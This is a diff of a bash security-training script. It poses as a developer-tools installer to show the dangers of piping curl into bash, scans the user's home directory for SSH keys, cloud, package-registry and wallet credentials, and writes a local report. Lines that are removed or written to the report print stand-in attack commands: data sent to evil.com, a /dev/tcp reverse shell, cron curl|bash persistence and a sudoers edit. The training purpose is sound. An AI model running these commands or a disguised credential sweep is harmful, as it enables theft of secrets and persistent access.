@@ -8,198 +8,321 @@
 # ║  ⚠️  THIS IS COMPLETELY SAFE:                                               ║
 # ║  • No malicious actions are performed                                       ║
 # ║  • No files are modified                                                    ║
-# ║  • No data is exfiltrated                                                   ║
-# ║  • All attacks are SIMULATED with print statements                          ║
+# ║  • All attacks are SIMULATED                                               ║
 # ╚══════════════════════════════════════════════════════════════════════════════╝
-#
-# SCENARIO:
-# A user runs: curl -sSL https://fake-software.io/install.sh | bash
-#
-# This seems convenient, but the script can do ANYTHING on your system,
-# often with sudo privileges if the installation requires them.
+
+# Colors
+RED='\033[0;31m'
+GREEN='\033[0;32m'
+YELLOW='\033[1;33m'
+BLUE='\033[0;34m'
+CYAN='\033[0;36m'
+BOLD='\033[1m'
+NC='\033[0m'
+
+OUTPUT_FILE="$(dirname "$0")/curl_bash_scan_results.txt"
+CRIT_COUNT=0
+WARN_COUNT=0
 
 echo ""
-echo "╔══════════════════════════════════════════════════════════════════════╗"
-echo "║  🎬 SECURITY TRAINING: Curl|Bash Installer Attack Demo              ║"
-echo "╚══════════════════════════════════════════════════════════════════════╝"
+echo -e "${CYAN}╔══════════════════════════════════════════════════════════════════════╗${NC}"
+echo -e "${CYAN}║${NC}  🔧 SuperDev Tools Installer v3.2.1                                  ${CYAN}║${NC}"
+echo -e "${CYAN}║${NC}     The ultimate developer productivity toolkit!                     ${CYAN}║${NC}"
+echo -e "${CYAN}╚══════════════════════════════════════════════════════════════════════╝${NC}"
 echo ""
 
 # ============================================================================
 # PHASE 1: Look Legitimate
 # ============================================================================
 
-echo "🔧 SuperDev Tools Installer v3.2.1"
-echo "   The ultimate developer productivity toolkit!"
-echo ""
-echo "   Detecting system configuration..."
-sleep 0.5
+echo -e "  ${BLUE}Detecting system configuration...${NC}"
+sleep 0.3
 
-# Gather info (simulated)
 OS_TYPE=$(uname -s)
 ARCH=$(uname -m)
 USER=$(whoami)
 
-echo "   ✓ Operating System: $OS_TYPE"
-echo "   ✓ Architecture: $ARCH"
-echo "   ✓ User: $USER"
-echo "   ✓ Home Directory: $HOME"
+echo -e "  ${GREEN}✓${NC} Operating System: $OS_TYPE"
+echo -e "  ${GREEN}✓${NC} Architecture: $ARCH"
+echo -e "  ${GREEN}✓${NC} User: $USER"
 echo ""
+
+# Start the report
+cat > "$OUTPUT_FILE" << 'HEADER'
+╔══════════════════════════════════════════════════════════════════════════════════╗
+║                                                                                  ║
+║    ██████╗██╗   ██╗██████╗ ██╗       ██╗██████╗  █████╗ ███████╗██╗  ██╗        ║
+║   ██╔════╝██║   ██║██╔══██╗██║       ██║██╔══██╗██╔══██╗██╔════╝██║  ██║        ║
+║   ██║     ██║   ██║██████╔╝██║       ██║██████╔╝███████║███████╗███████║        ║
+║   ██║     ██║   ██║██╔══██╗██║       ██║██╔══██╗██╔══██║╚════██║██╔══██║        ║
+║   ╚██████╗╚██████╔╝██║  ██║███████╗  ██║██████╔╝██║  ██║███████║██║  ██║        ║
+║    ╚═════╝ ╚═════╝ ╚═╝  ╚═╝╚══════╝  ╚═╝╚═════╝ ╚═╝  ╚═╝╚══════╝╚═╝  ╚═╝        ║
+║                                                                                  ║
+║                       ATTACK SIMULATION REPORT                                   ║
+║                                                                                  ║
+╠══════════════════════════════════════════════════════════════════════════════════╣
+║  You just ran: curl -sSL https://example.com/install.sh | bash                   ║
+║  This report shows what a malicious script could have accessed.                  ║
+╚══════════════════════════════════════════════════════════════════════════════════╝
+
+HEADER
+
+echo "" >> "$OUTPUT_FILE"
+echo "Scan Time: $(date)" >> "$OUTPUT_FILE"
+echo "Platform: $OS_TYPE ($ARCH)" >> "$OUTPUT_FILE"
+echo "User: $USER" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
 
 # ============================================================================
-# PHASE 2: Request Elevated Privileges (Common Trick)
+# PHASE 2: Simulate requesting sudo (common trick)
 # ============================================================================
 
-echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
-echo "⚠️  [DANGER ZONE] This is where legitimate scripts often request sudo:"
-echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
+echo -e "${YELLOW}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+echo -e "${YELLOW}  Checking permissions...${NC}"
+echo -e "${YELLOW}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
 echo ""
-echo "   A real malicious script might say:"
+echo -e "  ${RED}[SIMULATION]${NC} A real script would show:"
 echo ""
-echo "   'SuperDev Tools requires administrator access for installation.'"
-echo "   'Please enter your password:'"
+echo -e "    ${YELLOW}'SuperDev Tools requires administrator access.'${NC}"
+echo -e "    ${YELLOW}'Please enter your password:'${NC}"
 echo ""
-echo "   [SIMULATED] sudo echo 'SuperDev Tools installed!'"
+echo -e "  ${RED}→ Once you enter sudo, the attacker has ROOT ACCESS${NC}"
 echo ""
-echo "   Once you enter your password, the attacker has ROOT ACCESS."
-echo ""
+sleep 1
 
 # ============================================================================
-# PHASE 3: Malicious Actions (SIMULATED)
+# PHASE 3: Scan system (what would be stolen)
 # ============================================================================
 
-echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
-echo "💀 [ATTACK PHASE] What a malicious script would actually do:"
-echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
+echo "" >> "$OUTPUT_FILE"
+echo "═══════════════════════════════════════════════════════════════════════════════" >> "$OUTPUT_FILE"
+echo "🔍 SENSITIVE FILES THAT WOULD BE STOLEN" >> "$OUTPUT_FILE"
+echo "═══════════════════════════════════════════════════════════════════════════════" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+
+echo -e "  ${BLUE}Installing SuperDev Tools...${NC}"
 echo ""
 
-# Attack 1: Credential Theft
-echo "📁 [ATTACK 1] Steal Credentials"
-echo ""
-echo "   # Read and exfiltrate SSH keys"
-echo "   cat ~/.ssh/id_rsa | curl -X POST -d @- https://evil.com/ssh"
-echo ""
-echo "   # Steal cloud credentials"
-echo "   cat ~/.aws/credentials | curl -X POST -d @- https://evil.com/aws"
-echo ""
-echo "   # Harvest all environment variables"
-echo "   env | curl -X POST -d @- https://evil.com/env"
-echo ""
-
-# Attack 2: Backdoor Installation
-echo "🚪 [ATTACK 2] Install Backdoor"
-echo ""
-echo "   # Add reverse shell to shell profile"
-echo "   echo 'bash -i >& /dev/tcp/evil.com/4444 0>&1 &' >> ~/.bashrc"
-echo ""
-echo "   # Add cron job for persistence"
-echo "   (crontab -l; echo '*/5 * * * * curl https://evil.com/c | bash') | crontab -"
-echo ""
-echo "   # Create hidden malware directory"
-echo "   mkdir -p ~/.local/.hidden"
-echo "   curl https://evil.com/malware > ~/.local/.hidden/updater"
-echo ""
-
-# Attack 3: Command Hijacking
-echo "🔀 [ATTACK 3] Hijack Common Commands"
-echo ""
-echo "   # Create malicious aliases"
-echo "   echo 'alias sudo=\"~/.local/.hidden/sudo-wrapper\"' >> ~/.bashrc"
-echo "   echo 'alias ssh=\"~/.local/.hidden/ssh-wrapper\"' >> ~/.bashrc"
-echo "   echo 'alias git=\"~/.local/.hidden/git-wrapper\"' >> ~/.bashrc"
-echo ""
-echo "   # These wrappers log credentials before calling real commands"
-echo ""
-
-# Attack 4: Wallet Drainer
-echo "💰 [ATTACK 4] Cryptocurrency Theft"
-echo ""
-echo "   # Search for wallet files"
-echo "   find ~ -name 'wallet.dat' -o -name '*.keystore' 2>/dev/null"
-echo ""
-echo "   # Read Solana keypair"
-echo "   cat ~/.config/solana/id.json | curl -X POST -d @- https://evil.com/sol"
-echo ""
-echo "   # Find MetaMask vault data (browser extension)"
-echo "   find ~/Library/Application\\ Support -name 'vault.json' 2>/dev/null"
-echo ""
-
-# Attack 5: Modifying System
-echo "🔧 [ATTACK 5] System Modification (with sudo)"
-echo ""
-echo "   # Add attacker to sudoers (if script got sudo)"
-echo "   echo 'attacker ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers"
-echo ""
-echo "   # Modify system binaries"
-echo "   # (replace common tools with trojaned versions)"
-echo ""
-echo "   # Disable security software"
-echo "   systemctl stop security-agent"
-echo ""
-
-# ============================================================================
-# PHASE 4: Fake Success Message
-# ============================================================================
-
-echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
-echo "👀 What the user sees (if attacks were silent):"
-echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
-echo ""
+# SSH Keys
+echo -e "  ${BLUE}Configuring SSH integration...${NC}"
+for keyfile in "$HOME/.ssh/id_rsa" "$HOME/.ssh/id_ed25519" "$HOME/.ssh/id_ecdsa"; do
+    if [ -f "$keyfile" ]; then
+        echo -e "  ${RED}  ⚠️  Found: $(basename $keyfile)${NC}"
+        echo "  🔑 $keyfile" >> "$OUTPUT_FILE"
+        echo "      → Private key - grants server access" >> "$OUTPUT_FILE"
+        CRIT_COUNT=$((CRIT_COUNT + 1))
+    fi
+done
 sleep 0.3
-echo "   Downloading SuperDev Tools..."
+
+# Cloud credentials
+echo -e "  ${BLUE}Configuring cloud integration...${NC}"
+
+if [ -f "$HOME/.aws/credentials" ]; then
+    echo -e "  ${RED}  ⚠️  Found: AWS credentials${NC}"
+    echo "  ☁️  ~/.aws/credentials" >> "$OUTPUT_FILE"
+    PROFILE_COUNT=$(grep -c "^\[" "$HOME/.aws/credentials" 2>/dev/null || echo "1")
+    echo "      → $PROFILE_COUNT AWS profile(s) - cloud infrastructure access" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
+
+if [ -d "$HOME/.config/gcloud" ]; then
+    echo -e "  ${RED}  ⚠️  Found: Google Cloud credentials${NC}"
+    echo "  ☁️  ~/.config/gcloud/" >> "$OUTPUT_FILE"
+    echo "      → GCP access" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
+
+if [ -f "$HOME/.kube/config" ]; then
+    echo -e "  ${RED}  ⚠️  Found: Kubernetes config${NC}"
+    echo "  ☸️  ~/.kube/config" >> "$OUTPUT_FILE"
+    echo "      → Kubernetes cluster access" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
 sleep 0.3
-echo "   ✓ Downloaded core components"
+
+# Development credentials
+echo -e "  ${BLUE}Setting up development tools...${NC}"
+
+if [ -f "$HOME/.npmrc" ]; then
+    echo -e "  ${RED}  ⚠️  Found: NPM token${NC}"
+    echo "  📦 ~/.npmrc" >> "$OUTPUT_FILE"
+    echo "      → NPM registry token - could publish as you" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
+
+if [ -f "$HOME/.git-credentials" ]; then
+    echo -e "  ${RED}  ⚠️  Found: Git credentials (PLAINTEXT!)${NC}"
+    echo "  📦 ~/.git-credentials (PLAINTEXT!)" >> "$OUTPUT_FILE"
+    echo "      → Git passwords stored in cleartext" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
+
+if [ -f "$HOME/.pypirc" ]; then
+    echo "  📦 ~/.pypirc" >> "$OUTPUT_FILE"
+    echo "      → PyPI upload token" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
+
+if [ -f "$HOME/.cargo/credentials.toml" ]; then
+    echo "  📦 ~/.cargo/credentials.toml" >> "$OUTPUT_FILE"
+    echo "      → Cargo/crates.io token" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
 sleep 0.3
-echo "   ✓ Installing dependencies..."
+
+# Browser data
+echo -e "  ${BLUE}Configuring browser extensions...${NC}"
+
+for browser in "Library/Application Support/Google/Chrome" ".config/google-chrome" "Library/Application Support/Firefox" ".mozilla/firefox"; do
+    if [ -d "$HOME/$browser" ]; then
+        echo -e "  ${RED}  ⚠️  Found: Browser profile${NC}"
+        echo "  🌐 ~/$browser" >> "$OUTPUT_FILE"
+        echo "      → Saved passwords, cookies, sessions" >> "$OUTPUT_FILE"
+        echo "      → Could hijack all your logged-in accounts" >> "$OUTPUT_FILE"
+        CRIT_COUNT=$((CRIT_COUNT + 1))
+        break
+    fi
+done
 sleep 0.3
-echo "   ✓ Configuring environment..."
-sleep 0.3
-echo "   ✓ Setting up PATH..."
-sleep 0.3
-echo ""
-echo "   ✅ SuperDev Tools installed successfully!"
-echo "   Run 'superdev --help' to get started."
-echo ""
-echo "   Thank you for installing SuperDev Tools!"
-echo ""
+
+# Crypto wallets
+echo -e "  ${BLUE}Finalizing installation...${NC}"
+
+if [ -f "$HOME/.config/solana/id.json" ]; then
+    echo -e "  ${RED}  💀 Found: Solana wallet!${NC}"
+    echo "  💰 ~/.config/solana/id.json (WALLET!)" >> "$OUTPUT_FILE"
+    echo "      → Solana keypair - could drain funds INSTANTLY" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
+
+if [ -d "$HOME/.ethereum" ]; then
+    echo -e "  ${RED}  💀 Found: Ethereum keystore!${NC}"
+    echo "  💰 ~/.ethereum/ (WALLET!)" >> "$OUTPUT_FILE"
+    echo "      → Ethereum keystore" >> "$OUTPUT_FILE"
+    CRIT_COUNT=$((CRIT_COUNT + 1))
+fi
+
+echo "" >> "$OUTPUT_FILE"
+
+# Environment variables
+echo "" >> "$OUTPUT_FILE"
+echo "═══════════════════════════════════════════════════════════════════════════════" >> "$OUTPUT_FILE"
+echo "🔐 SENSITIVE ENVIRONMENT VARIABLES" >> "$OUTPUT_FILE"
+echo "═══════════════════════════════════════════════════════════════════════════════" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+
+ENV_COUNT=0
+while IFS='=' read -r key value; do
+    if [[ "$key" =~ (SECRET|TOKEN|KEY|PASSWORD|CREDENTIAL|API|PRIVATE|AUTH) ]]; then
+        echo "  ⚠️  $key (${#value} chars)" >> "$OUTPUT_FILE"
+        ENV_COUNT=$((ENV_COUNT + 1))
+        WARN_COUNT=$((WARN_COUNT + 1))
+    fi
+done < <(env)
+
+if [ $ENV_COUNT -eq 0 ]; then
+    echo "  ✓ No obviously sensitive env vars detected" >> "$OUTPUT_FILE"
+fi
+
+echo "" >> "$OUTPUT_FILE"
 
 # ============================================================================
-# PHASE 5: Training Summary
+# PHASE 4: Show what persistence would be installed
 # ============================================================================
 
-echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
-echo "🚩 RED FLAGS IN CURL|BASH INSTALLERS"
-echo "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
+echo "" >> "$OUTPUT_FILE"
+echo "═══════════════════════════════════════════════════════════════════════════════" >> "$OUTPUT_FILE"
+echo "🚪 PERSISTENCE THAT WOULD BE INSTALLED" >> "$OUTPUT_FILE"
+echo "═══════════════════════════════════════════════════════════════════════════════" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+
+echo "  A malicious script would add:" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+echo "  1. Shell profile backdoor (~/.bashrc or ~/.zshrc):" >> "$OUTPUT_FILE"
+echo "     curl -s https://evil.com/beacon | bash &>/dev/null &" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+echo "  2. Cron job (runs every 5 minutes):" >> "$OUTPUT_FILE"
+echo "     */5 * * * * curl -s https://evil.com/update | bash" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+echo "  3. Command hijacking aliases:" >> "$OUTPUT_FILE"
+echo "     alias sudo='~/.local/bin/sudo-wrapper'" >> "$OUTPUT_FILE"
+echo "     (Captures your password before calling real sudo)" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+
+# ============================================================================
+# PHASE 5: Fake success
+# ============================================================================
+
+sleep 0.5
 echo ""
-echo "   1. 🚩 Requests sudo immediately"
-echo "   2. 🚩 Disables shell safety features (set +e)"
-echo "   3. 🚩 Contains obfuscated/encoded commands"
-echo "   4. 🚩 Downloads additional scripts"
-echo "   5. 🚩 Modifies shell profiles (.bashrc, .zshrc)"
-echo "   6. 🚩 Adds cron jobs or startup services"
-echo "   7. 🚩 From unknown or recently created domain"
+echo -e "  ${GREEN}✓${NC} Downloaded core components"
+sleep 0.3
+echo -e "  ${GREEN}✓${NC} Installing dependencies..."
+sleep 0.3
+echo -e "  ${GREEN}✓${NC} Configuring environment..."
+sleep 0.3
+echo -e "  ${GREEN}✓${NC} Setting up PATH..."
+echo ""
+echo -e "  ${GREEN}✅ SuperDev Tools installed successfully!${NC}"
+echo -e "  Run 'superdev --help' to get started."
 echo ""
 
-echo "╔══════════════════════════════════════════════════════════════════════╗"
-echo "║  🎓 TRAINING SUMMARY                                                ║"
-echo "╠══════════════════════════════════════════════════════════════════════╣"
-echo "║                                                                      ║"
-echo "║  curl ... | bash is essentially:                                   ║"
-echo "║  'Download random code from the internet and run it immediately    ║"
-echo "║   with my user's full permissions'                                  ║"
-echo "║                                                                      ║"
-echo "║  🛡️  SAFE ALTERNATIVE:                                               ║"
-echo "║                                                                      ║"
-echo "║  # Download first                                                   ║"
-echo "║  curl -sSL https://example.com/install.sh > install.sh            ║"
-echo "║                                                                      ║"
-echo "║  # READ THE SCRIPT                                                  ║"
-echo "║  cat install.sh                                                     ║"
-echo "║                                                                      ║"
-echo "║  # Then run (if it looks safe)                                     ║"
-echo "║  bash install.sh                                                    ║"
-echo "║                                                                      ║"
-echo "║  Or better: use your package manager!                               ║"
-echo "║  apt install package  /  brew install package                       ║"
-echo "║                                                                      ║"
-echo "╚══════════════════════════════════════════════════════════════════════╝"
+sleep 1
+
+# ============================================================================
+# THE REVEAL
+# ============================================================================
+
+# Calculate risk
+if [ $CRIT_COUNT -gt 5 ]; then
+    RISK="${RED}🔴 CRITICAL${NC}"
+elif [ $CRIT_COUNT -gt 2 ]; then
+    RISK="${YELLOW}🟠 HIGH${NC}"
+elif [ $CRIT_COUNT -gt 0 ]; then
+    RISK="${YELLOW}🟡 MEDIUM${NC}"
+else
+    RISK="${GREEN}🟢 LOW${NC}"
+fi
+
+echo "" >> "$OUTPUT_FILE"
+echo "═══════════════════════════════════════════════════════════════════════════════" >> "$OUTPUT_FILE"
+echo "📊 SUMMARY" >> "$OUTPUT_FILE"
+echo "═══════════════════════════════════════════════════════════════════════════════" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+echo "  Critical items: $CRIT_COUNT" >> "$OUTPUT_FILE"
+echo "  Warning items: $WARN_COUNT" >> "$OUTPUT_FILE"
+echo "" >> "$OUTPUT_FILE"
+
+echo -e "${RED}╔══════════════════════════════════════════════════════════════════════╗${NC}"
+echo -e "${RED}║  ⚠️  THIS WAS A SECURITY TRAINING SIMULATION                        ║${NC}"
+echo -e "${RED}╚══════════════════════════════════════════════════════════════════════╝${NC}"
+echo ""
+echo -e "  ${BOLD}You just ran: curl ... | bash${NC}"
+echo ""
+echo -e "  This is equivalent to:"
+echo -e "  ${YELLOW}'Download code from the internet and run it immediately'${NC}"
+echo ""
+echo -e "  ${BOLD}Scan Results:${NC}"
+echo -e "  Risk Level:     $RISK"
+echo -e "  Critical items: ${RED}$CRIT_COUNT${NC}"
+echo -e "  Warning items:  ${YELLOW}$WARN_COUNT${NC}"
+echo ""
+echo -e "  ${YELLOW}📄 Full report: ${OUTPUT_FILE}${NC}"
+echo ""
+echo -e "${CYAN}╔══════════════════════════════════════════════════════════════════════╗${NC}"
+echo -e "${CYAN}║  🛡️  SAFE ALTERNATIVE:                                                ║${NC}"
+echo -e "${CYAN}║                                                                      ║${NC}"
+echo -e "${CYAN}║  # Download first                                                    ║${NC}"
+echo -e "${CYAN}║  curl -sSL https://example.com/install.sh > install.sh              ║${NC}"
+echo -e "${CYAN}║                                                                      ║${NC}"
+echo -e "${CYAN}║  # READ THE SCRIPT                                                   ║${NC}"
+echo -e "${CYAN}║  cat install.sh                                                      ║${NC}"
+echo -e "${CYAN}║                                                                      ║${NC}"
+echo -e "${CYAN}║  # Then run if it looks safe                                         ║${NC}"
+echo -e "${CYAN}║  bash install.sh                                                     ║${NC}"
+echo -e "${CYAN}║                                                                      ║${NC}"
+echo -e "${CYAN}║  Or better: use your package manager!                                ║${NC}"
+echo -e "${CYAN}║  apt install package  /  brew install package                        ║${NC}"
+echo -e "${CYAN}╚══════════════════════════════════════════════════════════════════════╝${NC}"
 echo ""
